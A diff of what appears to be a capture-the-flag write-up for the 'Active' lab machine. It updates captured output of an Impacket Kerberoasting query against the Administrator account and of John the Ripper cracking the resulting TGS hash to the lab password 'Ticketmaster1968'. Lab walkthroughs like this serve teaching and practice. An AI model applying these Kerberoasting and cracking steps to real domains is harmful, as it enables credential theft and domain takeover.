@@ -254,7 +254,9 @@ Impacket v0.13.1 - Copyright Fortra, LLC and its affiliated companies
 
 ServicePrincipalName  Name           MemberOf                                                  PasswordLastSet             LastLogon                   Delegation 
 --------------------  -------------  --------------------------------------------------------  --------------------------  --------------------------  ----------
-active/CIFS:445       Administrator  CN=Group Policy Creator Owners,CN=Users,DC=active,DC=htb  2018-07-18 15:06:40.351723  2026-12-06 18:59:02.087379       
+active/CIFS:445       Administrator  CN=Group Policy Creator Owners,CN=Users,DC=active,DC=htb  2018-07-18 15:06:40.351723  2026-12-06 22:41:40.964176       
+
+[-] CCache file is not found. Skipping ...
 ```
 
 ![Kerberoasting Administrator](images/kerberoast-administrator.png)
@@ -283,7 +285,7 @@ Loaded 1 password hash (krb5tgs, Kerberos 5 TGS-REP etype 23 [MD4 HMAC-MD5 RC4])
 Will run 6 OpenMP threads
 Press 'q' or Ctrl-C to abort, 'h' for help, almost any other key for status
 Ticketmaster1968 (?)     
-1g 0:00:00:02 DONE (2026-12-06 19:51) 0.3745g/s 3947Kp/s 3947Kc/s 3947KC/s Tiffany95..ThirD#112991!
+1g 0:00:00:02 DONE (2026-12-06 23:09) 0.4132g/s 4354Kp/s 4354Kc/s 4354KC/s Tiffany95..ThirD#112991!
 Use the "--show" option to display all of the cracked passwords reliably
 Session completed
 ```
